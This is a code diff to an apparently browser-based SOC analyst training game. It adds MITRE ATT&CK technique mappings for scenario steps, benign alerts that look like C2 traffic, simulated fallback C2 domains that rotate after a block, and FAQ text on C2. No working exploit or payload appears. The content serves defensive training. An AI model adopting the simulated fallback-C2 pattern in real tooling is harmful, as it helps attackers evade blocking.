+ 'T1059.001':['Command and Scripting Interpreter: PowerShell','Execution'],
+ 'T1059.004':['Command and Scripting Interpreter: Unix Shell','Execution'],
+ 'T1059.007':['Command and Scripting Interpreter: JavaScript','Execution'],
+ 'T1047':['Windows Management Instrumentation','Execution'],
+ 'T1204.002':['User Execution: Malicious File','Execution'],
+ 'T1203':['Exploitation for Client Execution','Execution'],
+ 'T1609':['Container Administration Command','Execution'],
+ 'T1648':['Serverless Execution','Execution'],
+ 'T1053.005':['Scheduled Task/Job: Scheduled Task','Persistence'],
+ 'T1505.003':['Server Software Component: Web Shell','Persistence'],
+ 'T1136.001':['Create Account: Local Account','Persistence'],
+ 'T1136.003':['Create Account: Cloud Account','Persistence'],
+ 'T1098.001':['Account Manipulation: Additional Cloud Credentials','Persistence'],
+ 'T1098.005':['Account Manipulation: Device Registration','Persistence'],
+ 'T1098.007':['Account Manipulation: Additional Local or Domain Groups','Persistence'],
+ 'T1484.002':['Domain or Tenant Policy Modification: Trust Modification','Privilege Escalation'],
+ 'T1484.001':['Domain or Tenant Policy Modification: Group Policy Modification','Privilege Escalation'],
+ 'T1068':['Exploitation for Privilege Escalation','Privilege Escalation'],
+ 'T1611':['Escape to Host','Privilege Escalation'],
+ 'T1649':['Steal or Forge Authentication Certificates','Credential Access'],
+ 'T1137.005':['Office Application Startup: Outlook Rules','Persistence'],
+ 'T1564.008':['Hide Artifacts: Email Hiding Rules','Defense Evasion'],
+ 'T1562.001':['Impair Defenses: Disable or Modify Tools','Defense Evasion'],
+ 'T1562.006':['Impair Defenses: Indicator Blocking','Defense Evasion'],
+ 'T1562.008':['Impair Defenses: Disable or Modify Cloud Logs','Defense Evasion'],
+ 'T1070':['Indicator Removal','Defense Evasion'],
+ 'T1218.011':['System Binary Proxy Execution: Rundll32','Defense Evasion'],
+ 'T1553.005':['Subvert Trust Controls: Mark-of-the-Web Bypass','Defense Evasion'],
+ 'T1574.002':['Hijack Execution Flow: DLL Side-Loading','Defense Evasion'],
+ 'T1550.001':['Use Alternate Authentication Material: Application Access Token','Defense Evasion'],
+ 'T1550.002':['Use Alternate Authentication Material: Pass the Hash','Lateral Movement'],
+ 'T1550.003':['Use Alternate Authentication Material: Pass the Ticket','Lateral Movement'],
+ 'T1550.004':['Use Alternate Authentication Material: Web Session Cookie','Defense Evasion'],
+ 'T1606.002':['Forge Web Credentials: SAML Tokens','Credential Access'],
+ 'T1621':['Multi-Factor Authentication Request Generation','Credential Access'],
+ 'T1557':['Adversary-in-the-Middle','Credential Access'],
+ 'T1557.001':['Adversary-in-the-Middle: LLMNR/NBT-NS Poisoning and SMB Relay','Credential Access'],
+ 'T1558.001':['Steal or Forge Kerberos Tickets: Golden Ticket','Credential Access'],
+ 'T1558.003':['Steal or Forge Kerberos Tickets: Kerberoasting','Credential Access'],
+ 'T1003.001':['OS Credential Dumping: LSASS Memory','Credential Access'],
+ 'T1003.003':['OS Credential Dumping: NTDS','Credential Access'],
+ 'T1003.006':['OS Credential Dumping: DCSync','Credential Access'],
+ 'T1552.001':['Unsecured Credentials: Credentials In Files','Credential Access'],
+ 'T1552.005':['Unsecured Credentials: Cloud Instance Metadata API','Credential Access'],
+ 'T1555.003':['Credentials from Password Stores: Credentials from Web Browsers','Credential Access'],
+ 'T1555.005':['Credentials from Password Stores: Password Managers','Credential Access'],
+ 'T1539':['Steal Web Session Cookie','Credential Access'],
+ 'T1528':['Steal Application Access Token','Credential Access'],
+ 'T1187':['Forced Authentication','Credential Access'],
+ 'T1110.003':['Brute Force: Password Spraying','Credential Access'],
+ 'T1110.001':['Brute Force: Password Guessing','Credential Access'],
+ 'T1087.002':['Account Discovery: Domain Account','Discovery'],
+ 'T1087.004':['Account Discovery: Cloud Account','Discovery'],
+ 'T1069.002':['Permission Groups Discovery: Domain Groups','Discovery'],
+ 'T1046':['Network Service Discovery','Discovery'],
+ 'T1016':['System Network Configuration Discovery','Discovery'],
+ 'T1580':['Cloud Infrastructure Discovery','Discovery'],
+ 'T1619':['Cloud Storage Object Discovery','Discovery'],
+ 'T1021.001':['Remote Services: Remote Desktop Protocol','Lateral Movement'],
+ 'T1021.002':['Remote Services: SMB/Windows Admin Shares','Lateral Movement'],
+ 'T1534':['Internal Spearphishing','Lateral Movement'],
+ 'T1570':['Lateral Tool Transfer','Lateral Movement'],
+ 'T1005':['Data from Local System','Collection'],
+ 'T1039':['Data from Network Shared Drive','Collection'],
+ 'T1213.002':['Data from Information Repositories: Sharepoint','Collection'],
+ 'T1213':['Data from Information Repositories','Collection'],
+ 'T1114.002':['Email Collection: Remote Email Collection','Collection'],
+ 'T1114.003':['Email Collection: Email Forwarding Rule','Collection'],
+ 'T1530':['Data from Cloud Storage','Collection'],
+ 'T1074.001':['Data Staged: Local Data Staging','Collection'],
+ 'T1560.001':['Archive Collected Data: Archive via Utility','Collection'],
+ 'T1056.003':['Input Capture: Web Portal Capture','Collection'],
+ 'T1071.001':['Application Layer Protocol: Web Protocols','Command and Control'],
+ 'T1071.004':['Application Layer Protocol: DNS','Command and Control'],
+ 'T1572':['Protocol Tunneling','Command and Control'],
+ 'T1571':['Non-Standard Port','Command and Control'],
+ 'T1090.004':['Proxy: Domain Fronting','Command and Control'],
+ 'T1219':['Remote Access Software','Command and Control'],
+ 'T1102.002':['Web Service: Bidirectional Communication','Command and Control'],
+ 'T1090.002':['Proxy: External Proxy','Command and Control'],
+ 'T1090.001':['Proxy: Internal Proxy','Command and Control'],
+ 'T1105':['Ingress Tool Transfer','Command and Control'],
+ 'T1573.002':['Encrypted Channel: Asymmetric Cryptography','Command and Control'],
+ 'T1041':['Exfiltration Over C2 Channel','Exfiltration'],
+ 'T1048.003':['Exfiltration Over Unencrypted Non-C2 Protocol','Exfiltration'],
+ 'T1567.002':['Exfiltration to Cloud Storage','Exfiltration'],
+ 'T1537':['Transfer Data to Cloud Account','Exfiltration'],
+ 'T1020':['Automated Exfiltration','Exfiltration'],
+ 'T1486':['Data Encrypted for Impact','Impact'],
+ 'T1485':['Data Destruction','Impact'],
+ 'T1490':['Inhibit System Recovery','Impact'],
+ 'T1561.002':['Disk Wipe: Disk Structure Wipe','Impact'],
+ 'T1496':['Resource Hijacking','Impact'],
+ 'T1657':['Financial Theft','Impact'],
+ 'T1565.001':['Data Manipulation: Stored Data Manipulation','Impact'],
+ 'T1565.003':['Data Manipulation: Runtime Data Manipulation','Impact'],
+ 'T1491':['Defacement','Impact'],
+ 'T1531':['Account Access Removal','Impact'],
+ 'T1489':['Service Stop','Impact'],
+ 'T1499':['Endpoint Denial of Service','Impact'],
+ 'T1656':['Impersonation','Defense Evasion'],
+ 'T1098':['Account Manipulation','Persistence'],
+ 'T1593.003':['Search Open Websites/Domains: Code Repositories','Reconnaissance'],
+ 'T1555.006':['Credentials from Password Stores: Cloud Secrets Management Stores','Credential Access'],
+ 'T1048':['Exfiltration Over Alternative Protocol','Exfiltration'],
+ 'AML.T0051.001':['LLM Prompt Injection: Indirect (MITRE ATLAS)','Initial Access'],
+ // ATT&CK for ICS
+ 'T0843':['Program Download (ICS)','Lateral Movement'],
+ 'T0889':['Modify Program (ICS)','Persistence'],
+ 'T0836':['Modify Parameter (ICS)','Impair Process Control'],
+ 'T0878':['Alarm Suppression (ICS)','Inhibit Response Function'],
+ 'T0880':['Loss of Safety (ICS)','Impact'],
+ 'T0879':['Damage to Property (ICS)','Impact'],
+ 'T0882':['Theft of Operational Information (ICS)','Impact'],
+ 'T0886':['Remote Services (ICS)','Initial Access'],
+ 'T0828':['Loss of Productivity and Revenue (ICS)','Impact']
+};
+const STEP_ATT = {
+ n1c1:'T1566.001',n1c2:'T1059.001',n1c3:'T1053.005',n1c4:'T1558.003',n1c5:'T1021.002',n1c6:'T1003.001',n1c7:'T1003.006',n1s1:'T1621',n1s2:'T1114.003',
+ n2c1:'T1204.002',n2c2:'T1552.001',n2c3:'T1078.004',n2c4:'T1609',n2c5:'T1565.001',n2c6:'T1657',n2s1:'T1195.001',n2s2:'T1195.002',
+ n3c1:'T1199',n3c2:'T1219',n3c3:'T1078',n3c4:'T1565.001',n3c5:'T1657',n3s1:'T1039',n3s2:'T1041',
+ n4c1:'T0886',n4c2:'T0836',n4c3:'T0878',n4c4:'T1021.001',n4c5:'T1078',n4c6:'T1490',n4c7:'T1485',n4s1:'T0879',n4s2:'T0879',
+ n5c1:'T1190',n5c2:'T1552.001',n5c3:'T1021.001',n5c4:'T1562.001',n5c5:'T1003.001',n5c6:'T1484.001',n5c7:'T1486',n5s1:'T1552.001',n5s2:'T1020',
+ n6c1:'T1528',n6c2:'T1114.002',n6c3:'T1564.008',n6c4:'T1534',n6c5:'T1657',
+ n7c1:'T1553.005',n7c2:'T1087.002',n7c3:'T1649',n7c4:'T1550.003',n7c5:'T1098.007',n7c6:'T1003.006',
+ n8c1:'T1566.004',n8c2:'T1098.005',n8c3:'T1484.002',n8c4:'T1136.003',n8c5:'T1530',n8c6:'T1485',
+ n9c1:'T1557',n9c2:'T1550.004',n9c3:'T1213.002',n9c4:'T1534',n9c5:'T1565.001',n9c6:'T1657',
+ n10c1:'T1213',n10c2:'T1074.001',n10c3:'T1567.002',n10c4:'T1053.005',n10c5:'T1490',n10c6:'T1485',
+ n11c1:'T1190',n11c2:'T1136.001',n11c3:'T1552.001',n11c4:'T1562.006',n11c5:'T1110.003',n11c6:'T1552.001',n11c7:'T1486',
+ n12c1:'T1133',n12c2:'T1047',n12c3:'T1090.001',n12c4:'T1003.003',n12c5:'T1041',n12c6:'T0882',
+ n13c1:'T1189',n13c2:'T1068',n13c3:'T1562.001',n13c4:'T1003.001',n13c5:'T1490',n13c6:'T1486',
+ n14c1:'T1190',n14c2:'T1552.005',n14c3:'T1078.004',n14c4:'T1496',n14c5:'T1537',n14c6:'T1657',
+ n15c1:'T1190',n15c2:'T1505.003',n15c3:'T1552.001',n15c4:'T1505.003',n15c5:'T1059.001',n15c6:'T1021.001',n15c7:'T1486',
+ n16c1:'T1110.001',n16c2:'T1219',n16c3:'T1552.001',n16c4:'T1490',n16c5:'T1486',n16s1:'T1555.003',n16s2:'T1133',n16s3:'T1213',n16s4:'T1657',
+ n17c1:'T1195.002',n17c2:'T1574.002',n17c3:'T1539',n17c4:'T1555.005',n17c5:'T1558.001',n17c6:'T1484.001',
+ n18c1:'T1550.004',n18c2:'T1562.006',n18c3:'T1562.006',n18c4:'T1562.006',n18c5:'T1003.001',n18c6:'T1003.006',
+ n19c1:'T1068',n19c2:'T1071.004',n19c3:'T1039',n19c4:'T1048.003',n19c5:'T1657',
+ n20c1:'T1071.001',n20c2:'T1550.002',n20c3:'T1649',n20c4:'T1606.002',n20c5:'T1528',n20c6:'T1078',n20c7:'T1485',n20s1:'T1562.008',
+ n21c1:'T1071.001',n21c2:'T1550.002',n21c3:'T1484.002',n21c4:'T1039',n21c5:'T1003.001',n21c6:'T1003.006',
+ n22c1:'T1078.004',n22c2:'T1087.004',n22c3:'T1213.002',n22c4:'T1530',n22c5:'T1534',n22c6:'T1213',
+ n23c1:'T1110.003',n23c2:'T1021.001',n23c3:'T1552.001',n23c4:'T1490',n23c5:'T1570',n23c6:'T1486',
+ n24c1:'T1204.002',n24c2:'T1021.001',n24c3:'T1187',n24c4:'T1550.003',n24c5:'T1003.006',
+ n25c1:'T1557',n25c2:'T1213.002',n25c3:'T1567.002',n25c4:'T1114.003',n25c5:'T1657',
+ n26c1:'T1195.002',n26c2:'T1552.001',n26c3:'T1078.004',n26c4:'T1565.003',n26c5:'T1059.007',n26c6:'T1056.003',
+ n27c1:'T1190',n27c2:'T1609',n27c3:'T1611',n27c4:'T1552.005',n27c5:'T1555.006',n27c6:'T1537',
+ n28c1:'T1593.003',n28c2:'T1078.004',n28c3:'T1136.003',n28c4:'T1496',n28c5:'T1530',n28c6:'T1657',
+ n29c1:'T1550.001',n29c2:'T1213',n29c3:'T1552.001',n29c4:'T1078.004',n29c5:'T1530',
+ n30c1:'T1078.004',n30c2:'T1648',n30c3:'T1648',n30c4:'T1098.001',n30c5:'T1562.008',n30c6:'T1537',
+ n31c1:'T1091',n31c2:'T0889',n31c3:'T0843',n31c4:'T0880',n31c5:'T0879',
+ n32c1:'T1566.002',n32c2:'T1213',n32c3:'T1656',n32c4:'T1565.001',n32c5:'T1657',
+ n33c1:'T1200',n33c2:'T1200',n33c3:'T1046',n33c4:'T1557.001',n33c5:'T1003.006',
+ n34c1:'T1199',n34c2:'T1059.001',n34c3:'T1046',n34c4:'T1078',n34c5:'T1565.003',
+ n35c1:'T1219',n35c2:'T1078',n35c3:'T1486',n35c4:'T1486',n35c5:'T0828',
+ n36c1:'AML.T0051.001',n36c2:'T1213',n36c3:'T1048',n36c4:'T1565.001',n36c5:'T1657',
+ n37c1:'T1583.001',n37c2:'T1656',n37c3:'T1565.001',n37c4:'T1656',n37c5:'T1657',n37s1:'T1566.004',n37s2:'T1098.005',
+ n38c1:'T1195.002',n38c2:'T1218.011',n38c3:'T1003.001',n38c4:'T1561.002',n38c5:'T1561.002',
+ n39c1:'T1550.004',n39c2:'T1490',n39c3:'T1486',n39c4:'T1485',n39s1:'T1505.003',n39s2:'T1098.007',n39s3:'T1484.001',
+ n40c1:'T1071.001',n40c2:'T1550.002',n40c3:'T1552.001',n40c4:'T1098',n40c5:'T1078',n40c6:'T1485',n40s1:'AML.T0051.001',n40s2:'T1048'
+};
+
+Object.assign(STEP_ATT, {
+ n1k1:'T1071.001', n2k1:'T1102.002', n7k1:['T1071.001','T1090.004'], n11k1:'T1572', n13k1:['T1071.004','T1572'], n17k1:'T1102.002',
+ n23k1:'T1219', n24k1:['T1571','T1573.002'], n33k1:'T1572', n34k1:'T1572', n5k1:['T1105','T1071.001'],
+ // steps that also show execution or reconnaissance in their evidence
+ n1c1:['T1566.001','T1204.002'], n2c1:['T1204.002','T1059.001'], n7c1:['T1553.005','T1204.002','T1218.011'], n13c1:['T1189','T1059.001'],
+ n24c1:['T1204.002','T1059.001'], n34c2:['T1059.001','T1105'], n27c2:['T1609','T1059.004'], n12c2:['T1047','T1016'], n15c5:['T1059.001','T1087.002'],
+ n16c3:['T1059.001','T1552.001'], n5c1:['T1595.002','T1190','T1059.004'], n11c1:['T1595.002','T1190'], n14c1:['T1595.002','T1190'], n27c1:['T1595.002','T1190']
+});
+const attOf = id => { const v = STEP_ATT[id]; return v ? (Array.isArray(v) ? v : [v]) : []; };
+const TACTIC_ORDER = ['Reconnaissance','Resource Development','Initial Access','Execution','Persistence','Privilege Escalation','Defense Evasion','Credential Access','Discovery','Lateral Movement','Collection','Command and Control','Exfiltration','Impact','Inhibit Response Function','Impair Process Control'];
+// C2 fallback infrastructure: a blocked C2 domain is replaced once if the implant's host is still live
+const C2ALT = {'officecdn-sync.com':'msedge-telemetry.net','hr-portal-sync.azureedge.net':'hr-docs-cache.azureedge.net','trycloudflare.com':'ngrok-free.app',
+ 'wh-sync.cloud':'wh-cache.cloud','ngrok.io':'trycloudflare.com'};
+
 /* ============================== ENGINE ============================== */
 /* Carryover: 0–3 benign alerts at random times early in the shift (not labeled, so they can't be spotted by title) */
 const CARRYOVER = [
@@ -4321,6 +4599,36 @@ function siemLine(def,t){
  const tier = ['tier-1 (critical)','tier-2','tier-3'][Math.floor(Math.random()*3)], sim = [0,0,1,2,3,7,12,31][Math.floor(Math.random()*8)];
  const peer = Math.random()<0.45 ? ` peer=${PEER_IPS[Math.floor(Math.random()*PEER_IPS.length)]}` : '';
  return {t:t+0.05, src:'SIEM', text:`rule="${def.title}" asset=${tier} similar_alerts_30d=${sim}${peer}`};
+}
+/* Harmless traffic that looks like C2. One may show up at any point in a shift, so a beacon-style
+   alert is never a giveaway on its own: check the process, signer, destination owner and history. */
+const LOOKALIKE = [
+ {title:'Periodic outbound connections with a regular interval',desc:'A server keeps calling the same external site on a fixed timer.',sev:'Medium',src:'Proxy',
+  text:R`src=FS-02 process=KeystoneAgent.exe signer="Keystone Data Inc." dst=api.keystone-backup.com interval=300s jitter=0 count=12 first_seen=2y (contracted backup vendor)`,
+  hint:'Who signed the process, and how long has this been happening?',explain:'False positive. The contracted backup agent checks in every five minutes, exactly on time, and has for two years. Real implants usually add jitter and are new.'},
+ {title:'High-entropy DNS subdomains from one host',desc:'A workstation is resolving long, random-looking names.',sev:'Low',src:'DNS',
+  text:R`src=WS-SAL-12 process=EDRSensor.exe qname=<40-char hex>.hashlookup.edr-cloud.net zone=edr-cloud.net type=A count=880 first_seen=3y (file-hash reputation lookups)`,
+  hint:'Which process, and what is the zone?',explain:'False positive. Your EDR checks file hashes by encoding them in DNS names. Random-looking subdomains are normal for some security and CDN products.'},
+ {title:'Tunnel client connected out to the internet',desc:'A tunnel client on a dev server opened an outbound connection.',sev:'Medium',src:'EDR',
+  text:R`host=DEV-BUILD-02 image=C:\Program Files\cloudflared\cloudflared.exe signer="Cloudflare, Inc." service=cloudflared tunnel=harborline-dev account=Harborline Freight ref=NET-140 (approved exception)`,
+  hint:'Whose Cloudflare account is it?',explain:'False positive. A tunnel on Harborline\u2019s own Cloudflare account, installed as a service with an approved exception. The same tool in the attacker\u2019s hands is a quick tunnel on someone else\u2019s account.'},
+ {title:'Remote-access tool started a session',desc:'A remote-support session was opened to a server.',sev:'Medium',src:'EDR',
+  text:R`host=APP-11 image=C:\Program Files\LinkDesk\LinkDesk.exe signer="LinkDesk Ltd" session_by=Brightline IT (MSP) tech=jcarver ticket=REQ-4471 window=22:00–02:00 mode=attended`,
+  hint:'Ticket, window and who connected.',explain:'False positive. The MSP\u2019s approved tool, a named technician, a ticket, inside the maintenance window. Remote tools are only suspicious without those.'},
+ {title:'Process polling a cloud API on a schedule',desc:'A process is calling Microsoft Graph every couple of minutes.',sev:'Low',src:'Proxy',
+  text:R`src=WS-FIN-07 process=OneDrive.exe signer="Microsoft Corporation" dst=graph.microsoft.com path=/v1.0/me/drive/root/delta interval=120s tenant=harborline.com`,
+  hint:'Whose tenant?',explain:'False positive. The OneDrive client syncing to Harborline\u2019s own tenant. Graph-based C2 looks similar, but it talks to an outside tenant.'},
+ {title:'TLS on a non-standard port',desc:'A workstation holds TLS sessions to the internet on port 8443.',sev:'Low',src:'Firewall',
+  text:R`src=WS-FAC-01 process=BadgeAdmin.exe signer="Kestrel Access Systems" dst=cloud.kestrel-access.com:8443 cert_issuer=DigiCert (valid) first_seen=14mo (badge system console)`,
+  hint:'Certificate, signer and history.',explain:'False positive. The badge system\u2019s cloud console uses 8443 with a valid public certificate and has for over a year. Odd ports are worth a look, not a verdict.'},
+ {title:'Appliance making outbound connections',desc:'A network appliance contacted a host on the internet.',sev:'Medium',src:'Firewall',
+  text:R`src=FW-01 dst=update.fortivault-vendor.com:443 purpose=signature update schedule=daily 00:30 cert=valid (vendor CA) bytes_in=48MB`,
+  hint:'Is it the vendor\u2019s update host, on the usual schedule?',explain:'False positive. The firewall pulls its nightly signature update from the vendor. An appliance talking to a random VPS is a different story.'}
+];
+function pickLookalike(){
+ if (Math.random() < 0.4) return [];
+ const c = LOOKALIKE[Math.floor(Math.random()*LOOKALIKE.length)], t = Math.round((30+Math.random()*210)*10)/10;
+ return [{id:'lk0',t,sev:c.sev,src:c.src,title:c.title,desc:c.desc,ev:[[t,c.src,c.text,1]],hint:c.hint,explain:c.explain}];
 }
 function pickCarryover(){
  const pool = CARRYOVER.slice(), out = [], r = Math.random();
@@ -4406,7 +4714,8 @@ function recordRun(){
  if (coll>=300){ RUN.warnings++; ev.push({k:'warn',t:`Written warning #${RUN.warnings}: business disruption (−${coll} pts) from containing innocent systems.`});
   if (RUN.warnings%3===0){ RUN.strikes++; ev.push({k:'strike',t:`Strike ${RUN.strikes} of 3: third written warning.`}); } }
  RUN.nights[SC.id] = {grade:r.grade,score:r.total,pct:r.pct,breach:!!S.breach,oc:r.oc,tpOk:tp.filter(a=>a.result==='ok').length,tpT:tp.length,
-  fpOk:fp.filter(a=>a.result==='ok').length,fpT:fp.length,mttr:closed.length?closed.reduce((t,a)=>t+(a.firstClosedAt-a.arrived),0)/closed.length:null,coll,ev};
+  fpOk:fp.filter(a=>a.result==='ok').length,fpT:fp.length,
+  att:{hit:tp.filter(a=>a.result==='ok').flatMap(a=>attOf(a.id)),miss:tp.filter(a=>a.result!=='ok').flatMap(a=>attOf(a.id))},mttr:closed.length?closed.reduce((t,a)=>t+(a.firstClosedAt-a.arrived),0)/closed.length:null,coll,ev};
  const wkNights = SCN.filter(x=>x.week===SC.week);
  if (RUN.strikes<3 && RUN.strikes>0 && wkNights[wkNights.length-1].id===SC.id && wkNights.every(x=>RUN.nights[x.id] && !RUN.nights[x.id].breach)){
   RUN.strikes--; RUN.nights[SC.id].ev.push({k:'good',t:`Clean week: no breaches in Week ${SC.week}. One strike comes off your record (${RUN.strikes} of 3).`}); }
@@ -4447,6 +4756,15 @@ function verdictWhy(day,st,vc){
  else { if (vc==='good') return ''; if (RUN.strikes>=2) r.push(`${RUN.strikes} strikes`); if (st.gpa<2.5) r.push(st.gpa<1.5?'an overall grade below C\u2212':'an overall grade below B\u2212'); }
  return `<p class="why ${vc}">Why: ${r.join(' and ')}.${day<90?' A clean week clears a strike.':''}</p>`;
 }
+function attGrid(){
+ const recs = SCN.map(s=>RUN.nights[s.id]).filter(x=>x&&x.att); if (!recs.length) return '';
+ const by = {};
+ for (const r of recs){ for (const t of r.att.hit){ const k = (ATTACK[t]||[])[1]; if (k){ (by[k]=by[k]||{hit:0,miss:0,ts:new Set()}).hit++; by[k].ts.add(t); } }
+  for (const t of r.att.miss){ const k = (ATTACK[t]||[])[1]; if (k){ (by[k]=by[k]||{hit:0,miss:0,ts:new Set()}).miss++; by[k].ts.add(t); } } }
+ const rows = TACTIC_ORDER.filter(k=>by[k]).map(k=>{ const b = by[k], tot = b.hit+b.miss, pct = Math.round(100*b.hit/tot);
+  return `<div class="tac"><span>${esc(k)}</span><div class="bar"><i style="width:${pct}%" class="${pct>=75?'ok':pct>=50?'mid':'bad'}"></i></div><b>${b.hit}/${tot}</b><small>${[...b.ts].sort().join(' · ')}</small></div>`; }).join('');
+ return `<h4>MITRE ATT&amp;CK coverage <small>real-attack alerts you called right, by tactic</small></h4><div class="card tacs">${rows}</div>`;
+}
 function renderReview(n){
  stopLoop(); S = null; const day = REVIEW_AT[n], st = runStats(); const [vc,verdict] = verdictFor(day, st);
  RUN.reviews[n] = {day,verdict,gpa:st.gpa,letter:st.letter};
@@ -4468,6 +4786,7 @@ function renderReview(n){
    <div class="ln"><span>Breaches</span><b class="${st.breaches?'neg':'pos'}">${st.breaches}</b></div>
    <div class="ln"><span>Business disruption</span><b class="${st.coll?'neg':'pos'}">${st.coll?'−'+st.coll:'0'}</b></div></div>
   <h4>Grades by week</h4><div class="lines">${weeks}</div>
+  ${attGrid()}
   <div class="row">
    ${RUN.status==='fired'?`<button class="primary" data-act="fired">Continue</button>`:
      next?`<button class="primary" data-act="prob-continue">Shift ${next.num}: ${esc(next.name)} →</button>`:
@@ -4550,7 +4869,7 @@ function startGame(id,mode,prepared){
       chains:SC.chains.map(c=>({def:c,ptr:0,delay:(c.nojitter||SC.tutorial)?0:Math.floor(Math.random()*16),stopped:false,stoppedAt:null,fired:[],skipped:[],delayApplied:false})),
       noiseFired:new Set(),noiseEv:{},tab:'queue',stack:[],search:'',hints:0,armed:null,ver:0,lastBig:'',lastMin:-1,tixSeen:0,breach:null,result:null};
  SC.bg.forEach(b=>pushEv(b[0],b[1],b[2],false,'bg'));
- S.noise = (SC.tutorial ? [] : pickCarryover()).concat(SC.noise);
+ S.noise = (SC.tutorial ? [] : pickCarryover().concat(pickLookalike())).concat(SC.noise);
  if (SC.tutorial) S.speed = 0;
  S.noise.forEach(n=>{ S.noiseEv[n.id] = n.ev.map(e=>pushEv(e[0],e[1],e[2],e[3],'noise')); });
  renderGame(); process(); refresh(true); startLoop();
@@ -4607,29 +4926,35 @@ function rotateInfra(ch,st){
  for (const r of st.req||[]){
   const opts = Array.isArray(r) ? r : [r];
   if (opts.some(active)) continue;
-  const ip = opts.find(o=>o.startsWith('ip:') && S.contained.has(o) && ENTS[o] && ENTS[o].cost===0 && isExternal(ENTS[o]) && !(ch.rotated||[]).includes(o));
+  const ip = opts.find(o=>(o.startsWith('ip:') || (o.startsWith('domain:') && C2ALT[o.slice(7)] && !LAB[C2ALT[o.slice(7)]])) && S.contained.has(o) && ENTS[o] && ENTS[o].cost===0 && isExternal(ENTS[o]) && !(ch.rotated||[]).includes(o));
   if (!ip) return false;
   swaps.push(ip);
  }
  if (!swaps.length) return false;
  ch.rotated = (ch.rotated||[]).concat(swaps);
  for (const old of swaps){
-  const oldL = ENTS[old].label; let nl, g = 0;
-  do { nl = [pick(ATK_OCT),1+Math.floor(Math.random()*254),Math.floor(Math.random()*256),1+Math.floor(Math.random()*253)].join('.'); } while ((LAB[nl] || IP_ORGS.some(p=>nl.startsWith(p[0]))) && ++g<200);
-  const nid = 'ip:'+nl; SC.ents[nid] = ['External · hosting · no history', 0];
-  ENTS[nid] = {id:nid,kind:'ip',label:nl,info:SC.ents[nid][0],cost:0}; LAB[nl] = nid; buildEntRE();
+  const oldL = ENTS[old].label, kind = ENTS[old].kind; let nl, g = 0;
+  if (kind==='domain') nl = C2ALT[oldL];
+  else do { nl = [pick(ATK_OCT),1+Math.floor(Math.random()*254),Math.floor(Math.random()*256),1+Math.floor(Math.random()*253)].join('.'); } while ((LAB[nl] || IP_ORGS.some(p=>nl.startsWith(p[0]))) && ++g<200);
+  const nid = kind+':'+nl; SC.ents[nid] = [kind==='domain'?'Domain · first seen tonight':'External · hosting · no history', 0];
+  ENTS[nid] = {id:nid,kind,label:nl,info:SC.ents[nid][0],cost:0}; LAB[nl] = nid; buildEntRE();
   const re = new RegExp('(?<![\\w.\\-])'+rxEsc(oldL)+'(?![\\w\\-])','g');
   let shown = false;
   for (const x of ch.def.steps.slice(ch.ptr)){
    // the attacker still needs what they hold: the blocked IP's slot now depends on their live account/host/key
-   x.req = (x.req||[]).map(r=>{ const o = Array.isArray(r)?r:[r]; return o.includes(old) ? [...new Set(o.filter(v=>v!==old).concat(live))] : r; });
+   x.req = kind==='domain' ? (x.req||[]).map(r=>Array.isArray(r)?r.map(v=>v===old?nid:v):(r===old?nid:r))
+         : (x.req||[]).map(r=>{ const o = Array.isArray(r)?r:[r]; return o.includes(old) ? [...new Set(o.filter(v=>v!==old).concat(live))] : r; });
    const before = x.ev.map(e=>e[2]).join('\n');
    x.ev = x.ev.map(e=>[e[0],e[1],e[2].replace(re,nl),e[3]]);
    x.adds = (x.adds||[]).filter(a=>a!==old);
    if (!shown && re.test(before)){ x.adds.push(nid); shown = true; } re.lastIndex = 0;
    if (x.explain) x.explain = x.explain.replace(re,nl);
   }
-  pushEv(S.now,'Firewall',`deny src=${oldL} action=blocked hits=${3+Math.floor(Math.random()*20)} (SOAR block)`);
+  if (kind==='domain'){ // the implant falls back to its backup C2 domain; it shows up in the proxy a few minutes later
+   const h = live.find(a=>a.startsWith('host:')); S.footholds.add(nid);
+   pushEv(S.now+6+Math.floor(Math.random()*6),'Proxy',`src=${h?ENTS[h].label:'unknown'} dst=${nl} interval=60s jitter=±20% category=uncategorized first_seen=tonight (began right after ${oldL} was blocked)`);
+  }
+  pushEv(S.now, kind==='domain'?'Proxy':'Firewall', kind==='domain' ? `deny dst=${oldL} action=blocked hits=${3+Math.floor(Math.random()*20)} (SOAR block)` : `deny src=${oldL} action=blocked hits=${3+Math.floor(Math.random()*20)} (SOAR block)`);
  }
  ch.delay += 20 + Math.floor(Math.random()*16);
  return true;
@@ -4747,6 +5072,8 @@ const FAQ = [
   ['How is a shift graded?', 'Points for each alert you call correctly (a real attack is worth more than a false positive, with a bonus for closing within 30 minutes), points for everything compromised that you contain, and a big bonus for stopping the attack early. You lose points for wrong calls, alerts left open, compromised things still live at hand-off, innocent things you contained, and hints you used. Your total is compared with a perfect shift.'],
   ['What do the letters mean?', '<b>S</b> 90%+ of a perfect shift · <b>A</b> 75%+ · <b>B</b> 60%+ · <b>C</b> 45%+ · <b>D</b> 25%+ · <b>F</b> below that. If the attacker is still inside at hand-off, the best you can get is a D. If you stopped the attack but left something compromised live, the best you can get is a B.'],
   ['What are hints?', 'Most shifts have a senior analyst you can ask for a nudge on an alert. Each hint costs 50 points. Hell Weeks have no senior analyst, so no hints.'],
+  ['What is MITRE ATT&CK?', 'ATT&CK is the industry\u2019s shared catalogue of attacker behavior, kept by MITRE: tactics (the attacker\u2019s goal at that step, like Credential Access or Command and Control) and techniques (how they did it, like T1003.006 DCSync). Every attack step in the game is tagged with the real technique IDs. You see them in the debrief, tap one to open its page on attack.mitre.org, and your monthly review shows which tactics you catch and which you miss.'],
+  ['What is C2?', 'Command and control: how an implant takes orders once it\u2019s inside. Expect regular check-ins with a little random jitter, DNS tricks, tunnels like cloudflared or ngrok, remote-access tools, and C2 hidden in chat or cloud APIs. Harmless software does a lot of the same things, so check the process, who signed it, where it\u2019s going, and how long it\u2019s been doing it. Blocking a C2 domain or IP buys time; the implant usually has a backup. Isolating the host ends it.'],
   ['What are Hell Weeks?', 'The last week of each month. No hints, no related-tickets shortcut on alerts, and often two intrusions at once.']
  ]],
  ['Probation, strikes and reviews', [
@@ -5007,6 +5334,11 @@ function entBody(id){
   <h4>Related events <small>${evs.length}</small></h4>${evs.map(evHTML).join('') || '<p class="mu small">Nothing yet.</p>'}`;
 }
 
+function attURL(t){ return t.startsWith('AML.') ? 'https://atlas.mitre.org/techniques/'+t : 'https://attack.mitre.org/techniques/'+t.replace('.','/')+'/'; }
+function attHTML(id){
+ const ts = attOf(id); if (!ts.length) return '';
